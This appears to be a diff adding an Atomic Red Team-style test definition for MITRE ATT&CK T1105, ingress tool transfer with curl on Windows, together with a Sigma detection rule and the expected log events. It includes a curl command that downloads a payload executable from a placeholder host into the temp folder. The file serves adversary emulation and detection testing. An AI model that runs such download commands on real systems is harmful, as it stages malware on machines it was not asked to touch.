@@ -1,0 +1,26 @@
+id: T1105
+name: Ingress Tool Transfer (curl)
+tactic: command_and_control
+platform: windows
+risk_level: Low
+description: 'Atomic Red Team test: Ingress Tool Transfer (curl). MITRE ATT&CK T1105 - Command and Control.'
+mitre_attack:
+  tactic: Command and Control
+  tactic_id: TA0011
+  technique: Ingress Tool Transfer (curl)
+  subtechnique: null
+atomic_tests:
+- name: Ingress Tool Transfer (curl)
+  command: curl -o %temp%\payload_curl.exe https://raw.githubusercontent.test/payload.exe
+  cleanup: del %temp%\payload_curl.exe
+  elevation_required: false
+  supported_platforms:
+  - windows
+detection:
+  sigma_rule: "title: Ingress Tool Transfer (curl)\nlogsource:\n  category: process_creation\n  product: windows\ndetection:\n  selection:\n    Image|endswith: '\\curl.exe'\n    CommandLine|contains: '-o'\n\
+    \  condition: selection\n"
+  expected_logs:
+  - source: Security
+    event_id: 4688
+    description: Process creation event for Ingress Tool Transfer (curl)
+demo_output: curl download completed - payload saved to temp
